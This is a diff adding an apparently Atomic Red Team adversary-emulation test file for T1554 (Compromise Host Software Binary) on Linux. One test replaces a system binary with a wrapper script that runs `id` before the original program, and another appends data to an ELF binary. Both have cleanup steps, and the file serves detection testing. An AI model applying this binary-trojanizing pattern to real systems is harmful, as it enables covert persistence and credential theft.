@@ -1,0 +1,76 @@
+attack_technique: T1554
+display_name: Compromise Host Software Binary
+atomic_tests:
+- name: Replace a system binary with a wrapper that runs a payload (Linux)
+  description: |
+    Replaces a binary installed by the package manager with a shell script that first runs a harmless payload (`id`, written to a file) and then executes the original program, so the command keeps working for the user. Adversaries trojanize host binaries such as SSH clients in this way to keep access or collect credentials.
+    The original binary is kept next to the target with the suffix `.T1554.orig` and is restored by the cleanup command.
+    Upon successful execution, the target prints its version string, the output file contains the result of `id`, and package verification (for example `dpkg -V util-linux` or `rpm -V util-linux`) reports the target as modified.
+  supported_platforms:
+  - linux
+  input_arguments:
+    target_binary:
+      description: Binary to replace. Must be a regular file, not a symbolic link, and must accept --version
+      type: path
+      default: /usr/bin/whereis
+    output_file:
+      description: File written by the payload each time the replaced binary runs
+      type: path
+      default: /tmp/T1554_wrapper.txt
+  dependency_executor_name: sh
+  dependencies:
+  - description: |
+      The target binary must exist and must not be a symbolic link (#{target_binary})
+    prereq_command: |
+      if [ -f "#{target_binary}" ] && [ ! -L "#{target_binary}" ]; then exit 0; else exit 1; fi
+    get_prereq_command: |
+      echo "Set target_binary to an installed binary that is a regular file"; exit 1
+  executor:
+    command: |
+      if [ ! -f "#{target_binary}" ] || [ -L "#{target_binary}" ]; then echo "#{target_binary} is not a regular file"; exit 1; fi
+      [ -e "#{target_binary}.T1554.orig" ] || cp -a "#{target_binary}" "#{target_binary}.T1554.orig" || exit 1
+      echo '#!/bin/sh' > "#{target_binary}"
+      echo 'id >> "#{output_file}"' >> "#{target_binary}"
+      echo 'exec "#{target_binary}.T1554.orig" "$@"' >> "#{target_binary}"
+      "#{target_binary}" --version
+      cat "#{output_file}"
+    cleanup_command: |
+      if [ -f "#{target_binary}.T1554.orig" ]; then cp -a "#{target_binary}.T1554.orig" "#{target_binary}" && rm -f "#{target_binary}.T1554.orig"; fi
+      rm -f "#{output_file}"
+    name: sh
+    elevation_required: true
+- name: Append data to a system binary (Linux)
+  description: |
+    Appends a marker string to an ELF binary installed by the package manager. The program still works, but its size and hash no longer match the package database, as when an adversary patches or infects an existing binary instead of replacing it.
+    The original binary is kept next to the target with the suffix `.T1554.orig` and is restored by the cleanup command.
+    Upon successful execution, the target prints its version string and the two SHA-256 hashes shown are different.
+  supported_platforms:
+  - linux
+  input_arguments:
+    target_binary:
+      description: ELF binary to modify. Must be a regular file, not a symbolic link, and must accept --version
+      type: path
+      default: /usr/bin/whereis
+    marker:
+      description: Harmless string appended to the binary
+      type: string
+      default: atomic-red-team-T1554
+  dependency_executor_name: sh
+  dependencies:
+  - description: |
+      The target binary must exist and must not be a symbolic link (#{target_binary})
+    prereq_command: |
+      if [ -f "#{target_binary}" ] && [ ! -L "#{target_binary}" ]; then exit 0; else exit 1; fi
+    get_prereq_command: |
+      echo "Set target_binary to an installed binary that is a regular file"; exit 1
+  executor:
+    command: |
+      if [ ! -f "#{target_binary}" ] || [ -L "#{target_binary}" ]; then echo "#{target_binary} is not a regular file"; exit 1; fi
+      [ -e "#{target_binary}.T1554.orig" ] || cp -a "#{target_binary}" "#{target_binary}.T1554.orig" || exit 1
+      echo "#{marker}" >> "#{target_binary}"
+      "#{target_binary}" --version
+      sha256sum "#{target_binary}.T1554.orig" "#{target_binary}"
+    cleanup_command: |
+      if [ -f "#{target_binary}.T1554.orig" ]; then cp -a "#{target_binary}.T1554.orig" "#{target_binary}" && rm -f "#{target_binary}.T1554.orig"; fi
+    name: sh
+    elevation_required: true
